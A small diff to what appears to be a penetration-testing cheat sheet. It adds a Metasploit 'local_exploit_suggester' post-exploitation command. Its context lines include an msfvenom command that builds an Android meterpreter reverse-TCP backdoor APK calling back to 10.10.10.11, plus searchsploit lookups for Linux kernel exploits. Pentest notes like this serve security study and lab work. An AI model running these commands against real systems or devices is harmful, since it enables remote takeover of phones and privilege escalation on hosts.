@@ -229,10 +229,11 @@ Network scanning refers to a set of procedures used for identifying hosts, ports
 
 `msfvenom -p android/meterpreter/reverse_tcp --platform android -a dalvik LHOST=10.10.10.11 R > Desktop/Backdoor.apk`
 
-
 `searchsploit linux kernel 4.8.0`
 
 `searchsploit -m <code>`
+
+`run post/multi/recon/local_exploit_suggester`
 
 # Wireless Networks
 
